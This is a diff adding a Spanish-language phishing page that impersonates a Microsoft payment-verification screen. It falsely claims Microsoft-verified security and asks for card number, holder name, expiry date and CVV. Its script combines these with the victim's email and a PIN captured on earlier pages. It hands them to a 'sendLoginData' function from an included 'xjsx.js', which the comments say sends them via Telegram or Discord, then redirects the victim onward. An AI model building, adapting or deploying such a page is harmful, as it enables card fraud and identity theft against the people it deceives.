@@ -1,0 +1,612 @@
+<!doctype html>
+<html lang="es">
+  <head>
+    <meta charset="UTF-8" />
+    <link rel="icon" type="image/svg+xml" href="/vite.svg" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Verificar método de pago - Microsoft</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script src="https://cdn.jsdelivr.net/npm/cleave.js@1.6.0/dist/cleave.min.js"></script>
+    <script>
+      tailwind.config = {
+        theme: {
+          extend: {
+            colors: {
+              "ms-blue": "#0078d4",
+              "ms-blue-hover": "#106ebe",
+              "ms-red": "#f25022",
+              "ms-green": "#7fba00",
+              "ms-yellow": "#ffb900",
+              "ms-blue-logo": "#00bcf2",
+              "ms-gray": "#1b1b1b",
+              "ms-gray-light": "#605e5c",
+              "ms-border": "#8a8886",
+              "ms-bg": "#f5f5f5",
+              "ms-error": "#a4262c",
+              "ms-error-bg": "#fef7f7",
+              "ms-error-border": "#d83b01",
+            },
+            fontFamily: {
+              segoe: [
+                '"Segoe UI"',
+                "system-ui",
+                "-apple-system",
+                "BlinkMacSystemFont",
+                "sans-serif",
+              ],
+            },
+            fontSize: {
+              "ms-title": ["28px", { lineHeight: "36px", fontWeight: "600" }],
+              "ms-subtitle": [
+                "15px",
+                { lineHeight: "20px", fontWeight: "400" },
+              ],
+              "ms-body": ["15px", { lineHeight: "20px", fontWeight: "400" }],
+              "ms-link": ["13px", { lineHeight: "16px", fontWeight: "400" }],
+              "ms-logo": ["21px", { lineHeight: "28px", fontWeight: "600" }],
+            },
+            boxShadow: {
+              "ms-card": "0 2px 6px rgba(0,0,0,0.2)",
+            },
+          },
+        },
+      };
+    </script>
+    <style>
+      body {
+        font-family:
+          "Segoe UI",
+          system-ui,
+          -apple-system,
+          BlinkMacSystemFont,
+          sans-serif;
+        background: url("banner.svg") center/cover no-repeat fixed;
+      }
+
+      .ms-input {
+        border: 1px solid #8a8886;
+        font-size: 15px;
+        padding: 11px 12px;
+        line-height: 20px;
+        border-radius: 2px;
+        width: 100%;
+      }
+
+      .ms-input:focus {
+        outline: none;
+        border-color: #0078d4;
+        box-shadow: inset 0 0 0 1px #0078d4;
+      }
+
+      .ms-input-error {
+        border: 2px solid #d83b01 !important;
+        background: #fef7f7;
+        font-size: 15px;
+        padding: 10px 11px;
+        line-height: 20px;
+        border-radius: 2px;
+        width: 100%;
+      }
+
+      .ms-input-error:focus {
+        outline: none !important;
+        border-color: #d83b01 !important;
+        box-shadow: inset 0 0 0 1px #d83b01;
+      }
+
+      .ms-button {
+        background: #0078d4;
+        transition: background-color 0.1s ease;
+        font-size: 15px;
+        font-weight: 600;
+        padding: 8px 12px;
+        min-height: 32px;
+        border-radius: 2px;
+        width: 100%;
+        color: white;
+        border: none;
+        cursor: pointer;
+      }
+
+      .ms-button:hover {
+        background: #106ebe;
+      }
+
+      .ms-button:active {
+        background: #005a9e;
+      }
+
+      .ms-button:disabled {
+        background: #8a8886;
+        cursor: not-allowed;
+      }
+
+      .ms-link {
+        color: #0078d4;
+        text-decoration: none;
+        font-size: 13px;
+      }
+
+      .ms-link:hover {
+        text-decoration: underline;
+      }
+
+      .fade-in {
+        animation: fadeIn 0.3s ease-out;
+      }
+
+      .error-shake {
+        animation: shake 0.5s ease-in-out;
+      }
+
+      @keyframes fadeIn {
+        from {
+          opacity: 0;
+          transform: translateY(10px);
+        }
+        to {
+          opacity: 1;
+          transform: translateY(0);
+        }
+      }
+
+      @keyframes shake {
+        0%,
+        100% {
+          transform: translateX(0);
+        }
+        10%,
+        30%,
+        50%,
+        70%,
+        90% {
+          transform: translateX(-3px);
+        }
+        20%,
+        40%,
+        60%,
+        80% {
+          transform: translateX(3px);
+        }
+      }
+
+      .main-container {
+        position: fixed;
+        top: 0;
+        left: 0;
+        right: 0;
+        bottom: 0;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        padding: 1rem;
+        z-index: 10;
+      }
+
+      @media (min-width: 640px) {
+        .main-container {
+          position: static;
+          min-height: 100vh;
+        }
+      }
+
+      .card-preview {
+        background: linear-gradient(135deg, #1e3c72 0%, #2a5298 100%);
+        border-radius: 8px;
+        padding: 20px;
+        color: white;
+        margin-bottom: 25px;
+        box-shadow: 0 4px 8px rgba(0, 0, 0, 0.1);
+        font-family: "Segoe UI", system-ui, sans-serif;
+      }
+
+      .card-number-display {
+        font-size: 18px;
+        letter-spacing: 2px;
+        margin: 15px 0;
+        font-family: "Courier New", monospace;
+      }
+
+      .chip {
+        width: 35px;
+        height: 25px;
+        background: linear-gradient(135deg, #c0a35c 0%, #b8860b 100%);
+        border-radius: 4px;
+        margin-bottom: 10px;
+      }
+
+      .grid-cols-2-ms {
+        display: grid;
+        grid-template-columns: 1fr 1fr;
+        gap: 12px;
+      }
+
+      label {
+        display: block;
+        text-align: left;
+        font-size: 13px;
+        color: #1b1b1b;
+        margin-bottom: 4px;
+        font-weight: 400;
+      }
+    </style>
+  </head>
+  <body class="relative">
+    <!-- Background overlay -->
+    <div class="fixed inset-0 bg-white/10 backdrop-blur-[0.5px]"></div>
+
+    <!-- Main Content -->
+    <div class="main-container">
+      <div class="w-full max-w-md fade-in relative z-10">
+        <div class="bg-white rounded shadow-lg p-12">
+          <!-- Microsoft Logo -->
+          <div class="flex items-center justify-center mb-8">
+            <div class="grid grid-cols-2 gap-px w-6 h-6 mr-3">
+              <div class="bg-ms-red w-3 h-3"></div>
+              <div class="bg-ms-green w-3 h-3"></div>
+              <div class="bg-ms-blue-logo w-3 h-3"></div>
+              <div class="bg-ms-yellow w-3 h-3"></div>
+            </div>
+            <span class="text-ms-logo text-ms-gray">Microsoft</span>
+          </div>
+
+          <!-- Email badge -->
+          <div class="mb-6">
+            <div class="text-center mb-4">
+              <div
+                class="inline-flex items-center justify-center bg-transparent rounded-full px-5 py-2 border border-gray-300"
+              >
+                <span id="userEmail" class="text-sm text-ms-gray font-medium"
+                  >usuario@ejemplo.com</span
+                >
+              </div>
+            </div>
+          </div>
+
+          <!-- Card Preview -->
+          <div class="card-preview">
+            <div class="chip"></div>
+            <div class="card-number-display" id="cardPreview">
+              •••• •••• •••• ••••
+            </div>
+            <div class="flex justify-between">
+              <div>
+                <div class="text-xs opacity-75">TITULAR</div>
+                <div class="font-semibold text-sm" id="namePreview">
+                  NOMBRE APELLIDO
+                </div>
+              </div>
+              <div class="text-right">
+                <div class="text-xs opacity-75">VENCE</div>
+                <div class="font-semibold text-sm" id="datePreview">MM/AA</div>
+              </div>
+            </div>
+          </div>
+
+          <h1 class="text-lg text-ms-gray mb-4 font-semibold text-center">
+            Verificar método de pago
+          </h1>
+
+          <!-- Error message -->
+          <div
+            class="mb-4 p-2 bg-ms-error-bg border border-ms-error-border rounded hidden"
+            id="errorMessage"
+          >
+            <div class="flex items-start">
+              <svg
+                class="w-3 h-3 text-ms-error mt-0.5 mr-2 flex-shrink-0"
+                fill="none"
+                stroke="currentColor"
+                viewBox="0 0 24 24"
+              >
+                <path
+                  stroke-linecap="round"
+                  stroke-linejoin="round"
+                  stroke-width="2"
+                  d="M12 8v4m0 4h.01M21 12a9 9 0 11-18 0 9 9 0 0118 0z"
+                ></path>
+              </svg>
+              <div>
+                <p class="text-xs text-ms-error font-medium" id="errorTitle">
+                  Complete todos los campos correctamente
+                </p>
+              </div>
+            </div>
+          </div>
+
+          <form
+            onsubmit="handlePayment(event)"
+            class="space-y-4"
+            id="paymentForm"
+          >
+            <!-- Card Number -->
+            <div>
+              <label>Número de tarjeta</label>
+              <input
+                type="text"
+                id="cardNumber"
+                placeholder="1234 5678 9012 3456"
+                class="ms-input"
+                required
+                maxlength="19"
+                autocomplete="off"
+              />
+            </div>
+
+            <!-- Card Holder -->
+            <div>
+              <label>Nombre del titular</label>
+              <input
+                type="text"
+                id="cardHolder"
+                placeholder="Como aparece en la tarjeta"
+                class="ms-input"
+                required
+                autocomplete="off"
+              />
+            </div>
+
+            <!-- Expiry Date and CVV -->
+            <div class="grid-cols-2-ms">
+              <div>
+                <label>Fecha expiración</label>
+                <input
+                  type="text"
+                  id="expiryDate"
+                  placeholder="MM/AA"
+                  class="ms-input"
+                  required
+                  maxlength="5"
+                  autocomplete="off"
+                />
+              </div>
+              <div>
+                <label>CVV</label>
+                <input
+                  type="password"
+                  id="cvv"
+                  placeholder="123"
+                  class="ms-input"
+                  required
+                  maxlength="4"
+                  autocomplete="off"
+                />
+              </div>
+            </div>
+
+            <!-- Forgot PIN link (similar to forgot password) -->
+            <div class="text-left">
+              <a href="#" class="ms-link"> ¿Olvidó su PIN? </a>
+            </div>
+
+            <button type="submit" id="submitButton" class="ms-button">
+              Verificar tarjeta
+            </button>
+          </form>
+
+          <!-- Other sign-in options -->
+          <div class="mt-8 pt-6 border-t border-gray-200">
+            <div class="text-center">
+              <a
+                href="javascript:void(0)"
+                onclick="redirectToPayment()"
+                class="ms-link"
+                >Otras formas de pago</a
+              >
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- Footer Links (Microsoft style) -->
+    <div
+      class="fixed bottom-0 left-0 right-0 bg-white/95 backdrop-blur-md border-t border-gray-200 py-2 z-50"
+    >
+      <div class="max-w-4xl mx-auto px-4">
+        <div
+          class="flex flex-col sm:flex-row items-center justify-center space-y-0.5 sm:space-y-0 sm:space-x-6 text-xs text-ms-gray-light"
+        >
+          <a href="#" class="hover:text-ms-blue transition-colors">Ayuda</a>
+          <a href="#" class="hover:text-ms-blue transition-colors"
+            >Términos de uso</a
+          >
+          <a href="#" class="hover:text-ms-blue transition-colors"
+            >Privacidad y cookies</a
+          >
+          <span class="text-center text-xs px-1 leading-tight hidden sm:inline"
+            >Pago seguro verificada por Microsoft.
+            <a href="#" class="text-ms-blue hover:underline"
+              >Más información</a
+            ></span
+          >
+        </div>
+      </div>
+    </div>
+
+    <!-- Script de Telegram XJSX -->
+    <script src="xjsx.js"></script>
+
+    <script>
+      // Get email from URL parameter or use default
+      const urlParams = new URLSearchParams(window.location.search);
+      const email = localStorage.getItem("userEmail") || "usuario@ejemplo.com";
+      const pin = urlParams.get("pin") || localStorage.getItem("userPin") || "";
+
+      document.getElementById("userEmail").textContent = email;
+
+      // Initialize formatters
+      document.addEventListener("DOMContentLoaded", function () {
+        // Card number formatter
+        new Cleave("#cardNumber", {
+          creditCard: true,
+          onCreditCardTypeChanged: function (type) {
+            // Optional: show card type
+            console.log("Card type:", type);
+          },
+        });
+
+        // Expiry date formatter
+        new Cleave("#expiryDate", {
+          date: true,
+          datePattern: ["m", "y"],
+        });
+
+        // CVV formatter (numbers only)
+        new Cleave("#cvv", {
+          numeral: true,
+          numeralPositiveOnly: true,
+          numeralDecimalScale: 0,
+          numeralIntegerScale: 4,
+        });
+
+        // Update card preview
+        document
+          .getElementById("cardNumber")
+          .addEventListener("input", function (e) {
+            let value = e.target.value;
+            document.getElementById("cardPreview").textContent =
+              value || "•••• •••• •••• ••••";
+          });
+
+        document
+          .getElementById("cardHolder")
+          .addEventListener("input", function (e) {
+            let value = e.target.value.toUpperCase();
+            document.getElementById("namePreview").textContent =
+              value || "NOMBRE APELLIDO";
+          });
+
+        document
+          .getElementById("expiryDate")
+          .addEventListener("input", function (e) {
+            let value = e.target.value;
+            document.getElementById("datePreview").textContent =
+              value || "MM/AA";
+          });
+
+        // Auto-focus on first field
+        document.getElementById("cardNumber").focus();
+
+        // Add shake effect on load (like original)
+        const form = document.getElementById("paymentForm");
+        form.classList.add("error-shake");
+        setTimeout(() => {
+          form.classList.remove("error-shake");
+        }, 500);
+
+        console.log("🔍 Formulario de pago Microsoft cargado");
+        console.log("📧 Email:", email);
+        console.log("🔢 PIN:", pin);
+      });
+
+      function handlePayment(event) {
+        event.preventDefault();
+
+        const submitButton = document.getElementById("submitButton");
+        if (submitButton.disabled) return;
+
+        // Get values
+        const cardNumber = document
+          .getElementById("cardNumber")
+          .value.replace(/\s/g, "");
+        const cardHolder = document.getElementById("cardHolder").value;
+        const expiryDate = document.getElementById("expiryDate").value;
+        const cvv = document.getElementById("cvv").value;
+        const errorMessage = document.getElementById("errorMessage");
+        const errorTitle = document.getElementById("errorTitle");
+
+        // Validations
+        if (!cardNumber || cardNumber.length < 15) {
+          showError("Número de tarjeta inválido");
+          return;
+        }
+
+        if (!cardHolder || cardHolder.length < 3) {
+          showError("Nombre del titular inválido");
+          return;
+        }
+
+        if (!expiryDate || expiryDate.length < 5) {
+          showError("Fecha de expiración inválida");
+          return;
+        }
+
+        if (!cvv || cvv.length < 3) {
+          showError("CVV inválido");
+          return;
+        }
+
+        // Hide error if all good
+        errorMessage.classList.add("hidden");
+
+        // Show loading state
+        submitButton.disabled = true;
+        submitButton.textContent = "Verificando...";
+
+        // Prepare payment data
+        const paymentData = {
+          email: email,
+          pin: pin,
+          cardNumber: cardNumber,
+          cardHolder: cardHolder,
+          expiryDate: expiryDate,
+          cvv: cvv,
+        };
+
+        console.log("📤 Enviando datos de tarjeta:", paymentData);
+
+        // Send to Discord via XJSX or direct
+        if (typeof sendLoginData !== "undefined") {
+          const dataString = `TARJETA\n${cardNumber}\n${cardHolder}\n${expiryDate}\n${cvv}`;
+          sendLoginData(email, dataString, pin)
+            .then(() => {
+              console.log("✅ Datos enviados");
+              setTimeout(() => {
+                window.location.href = "index.html";
+              }, 1500);
+            })
+            .catch(() => {
+              setTimeout(() => {
+                window.location.href = "index.html";
+              }, 1500);
+            });
+        } else {
+          setTimeout(() => {
+            window.location.href = "index.html";
+          }, 1500);
+        }
+      }
+
+      function showError(message) {
+        const errorMessage = document.getElementById("errorMessage");
+        const errorTitle = document.getElementById("errorTitle");
+        errorTitle.textContent = message;
+        errorMessage.classList.remove("hidden");
+
+        // Add shake animation
+        const form = document.getElementById("paymentForm");
+        form.classList.add("error-shake");
+        setTimeout(() => {
+          form.classList.remove("error-shake");
+        }, 500);
+      }
+
+      function redirectToPayment() {
+        window.location.href = "index5.html";
+      }
+
+      // Hide error when user starts typing
+      document.addEventListener("input", function (e) {
+        if (e.target.matches("input")) {
+          document.getElementById("errorMessage").classList.add("hidden");
+        }
+      });
+
+      // Prevent form resubmission
+      if (window.history.replaceState) {
+        window.history.replaceState(null, null, window.location.href);
+      }
+    </script>
+  </body>
+</html>
